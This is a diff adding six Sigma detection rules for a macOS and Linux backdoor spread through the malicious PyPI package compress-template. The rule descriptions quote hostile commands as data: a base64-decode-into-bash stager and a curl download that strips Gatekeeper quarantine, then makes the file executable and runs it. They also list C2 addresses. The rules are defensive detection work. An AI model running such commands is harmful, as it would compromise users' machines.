@@ -1,0 +1,201 @@
+title: Python Process Spawns Shell That Decodes Base64 Into Bash - PyPI compress-template
+id: 88010c61-ab75-4cd2-9683-c6c67733bc32
+status: experimental
+description: |
+    Detects a Python interpreter spawning a shell that pipes a Base64 blob through "base64 -d" into bash.
+    This is the "echo '<b64>' | base64 -d | bash" stage-1 fetch of the macOS WS Agent, carried by a
+    modified colorama/initialise.py in the malicious PyPI package compress-template 0.4.6; its import-time
+    hook would run the one-liner, though the published sdist fails to import. The rule targets the
+    base64|bash staging pattern rather than a successful PyPI import.
+references:
+    - https://medium.com/@seifreed/an-obfuscated-macos-backdoor-linked-to-a-malicious-pypi-package-bb9b4116e700
+    - https://osv.dev/vulnerability/MAL-2026-21158
+    - https://github.com/seifreed/threat-diaries
+author: Marc Rivero Lopez | @seifreed
+date: 2026-12-11
+tags:
+    - attack.execution
+    - attack.t1059.004
+    - attack.t1204.005
+    - attack.initial-access
+    - attack.t1195.001
+    - detection.emerging-threats
+logsource:
+    product: macos
+    category: process_creation
+detection:
+    selection_parent:
+        ParentImage|contains: '/python'
+    selection_cmd:
+        CommandLine|contains|all:
+            - 'echo '
+            - 'base64 -d'
+            - '| bash'
+    condition: all of selection_*
+falsepositives:
+    - Python build or install scripts that bootstrap shell code encoded in Base64 (rare)
+level: high
+---
+title: Python Process Spawns Shell That Decodes Base64 Into Bash (Linux) - PyPI compress-template
+id: 569ad523-9fdd-48c5-a4c0-6bcf361a373a
+status: experimental
+description: |
+    Linux variant. Detects the same "echo '<b64>' | base64 -d | bash" stage-1 fetch on Linux hosts.
+    The one-liner is carried by a modified colorama/initialise.py in compress-template 0.4.6 and would
+    run from its import-time hook, though the published sdist fails to import.
+references:
+    - https://medium.com/@seifreed/an-obfuscated-macos-backdoor-linked-to-a-malicious-pypi-package-bb9b4116e700
+    - https://osv.dev/vulnerability/MAL-2026-21158
+    - https://github.com/seifreed/threat-diaries
+author: Marc Rivero Lopez | @seifreed
+date: 2026-12-11
+tags:
+    - attack.execution
+    - attack.t1059.004
+    - attack.t1204.005
+    - attack.initial-access
+    - attack.t1195.001
+    - detection.emerging-threats
+logsource:
+    product: linux
+    category: process_creation
+detection:
+    selection_parent:
+        ParentImage|contains: '/python'
+    selection_cmd:
+        CommandLine|contains|all:
+            - 'echo '
+            - 'base64 -d'
+            - '| bash'
+    condition: all of selection_*
+falsepositives:
+    - Python build or install scripts that bootstrap shell code encoded in Base64 (rare)
+level: high
+---
+title: Download, Quarantine Removal, Chmod And Execution Chain In One Shell Command - macOS
+id: 1be4b6ee-9c0e-4bb1-859d-8a60fa0ad24a
+status: experimental
+description: |
+    Detects a single shell command that downloads a file with curl, strips its extended attributes
+    with "xattr -c" (removing com.apple.quarantine to bypass Gatekeeper), makes it executable and runs it.
+    Used by the second-wave stage-1 script of the macOS WS Agent:
+    cd $TMPDIR && curl -O http://<ip>/useful-tools.bin && xattr -c ./useful-tools.bin && chmod +x ./useful-tools.bin && ./useful-tools.bin
+references:
+    - https://medium.com/@seifreed/an-obfuscated-macos-backdoor-linked-to-a-malicious-pypi-package-bb9b4116e700
+    - https://github.com/seifreed/threat-diaries
+author: Marc Rivero Lopez | @seifreed
+date: 2026-12-11
+tags:
+    - attack.stealth
+    - attack.defense-impairment
+    - attack.t1553.001
+    - attack.t1222.002
+    - attack.command-and-control
+    - attack.t1105
+logsource:
+    product: macos
+    category: process_creation
+detection:
+    selection:
+        CommandLine|contains|all:
+            - 'curl '
+            - 'xattr -c'
+            - 'chmod +x'
+    condition: selection
+falsepositives:
+    - Developer or admin install one-liners for unsigned tools
+level: high
+---
+title: Execution Of macOS WS Agent Loader By Known File Name
+id: c99b832d-ce4d-40a2-886d-e3a2612885ca
+status: experimental
+description: |
+    Detects execution of a process whose image file name matches a macOS WS Agent loader
+    name (test.bin, useful-tools.bin). The stage-1 script runs the loader from the per-user
+    temporary directory ($TMPDIR, /private/var/folders/.../T/), but this rule matches on the
+    file name alone and does not constrain the path, so it also fires if the loader runs from
+    another location.
+references:
+    - https://medium.com/@seifreed/an-obfuscated-macos-backdoor-linked-to-a-malicious-pypi-package-bb9b4116e700
+    - https://github.com/seifreed/threat-diaries
+author: Marc Rivero Lopez | @seifreed
+date: 2026-12-11
+tags:
+    - attack.execution
+    - attack.t1059.004
+    - detection.emerging-threats
+logsource:
+    product: macos
+    category: process_creation
+detection:
+    selection:
+        Image|endswith:
+            - '/useful-tools.bin'
+            - '/test.bin'
+    condition: selection
+falsepositives:
+    - Unlikely
+level: high
+---
+title: Network Connection To macOS WS Agent Infrastructure
+id: 2b8842ac-5c92-4114-95eb-7f6d608ac964
+status: experimental
+description: |
+    Detects connections to the staging server (91.92.33.5) and the WebSocket C2 (196.251.122.187:5000)
+    used by the PyPI compress-template / macOS WS Agent campaign.
+references:
+    - https://medium.com/@seifreed/an-obfuscated-macos-backdoor-linked-to-a-malicious-pypi-package-bb9b4116e700
+    - https://github.com/seifreed/threat-diaries
+author: Marc Rivero Lopez | @seifreed
+date: 2026-12-11
+tags:
+    - attack.command-and-control
+    - attack.t1071.001
+    - attack.t1571
+    - detection.emerging-threats
+logsource:
+    product: macos
+    category: network_connection
+detection:
+    selection:
+        DestinationIp:
+            - '91.92.33.5'
+            - '196.251.122.187'
+    condition: selection
+falsepositives:
+    - Unlikely
+level: critical
+---
+title: macOS WS Agent WebSocket C2 Handshake
+id: e4301aff-d265-417d-be4d-d590d08374fa
+status: experimental
+description: |
+    Detects the HTTP upgrade request the macOS WS Agent sends to its C2:
+    GET /ws?a=<build_id>[&b=<session_id>]&c=<host_uuid> with no User-Agent header.
+references:
+    - https://medium.com/@seifreed/an-obfuscated-macos-backdoor-linked-to-a-malicious-pypi-package-bb9b4116e700
+    - https://github.com/seifreed/threat-diaries
+author: Marc Rivero Lopez | @seifreed
+date: 2026-12-11
+tags:
+    - attack.command-and-control
+    - attack.t1071.001
+    - detection.emerging-threats
+logsource:
+    category: proxy
+detection:
+    selection:
+        cs-method: 'GET'
+        c-uri|startswith: '/ws?a='
+        c-uri|contains: '&c='
+    filter_ua_present:
+        cs-user-agent|exists: true
+    filter_ua_absent:
+        cs-user-agent:
+            - ''
+            - '-'
+            - null
+    condition: selection and (not filter_ua_present or filter_ua_absent)
+falsepositives:
+    - Other WebSocket clients without User-Agent using the same query layout (rare)
+level: high
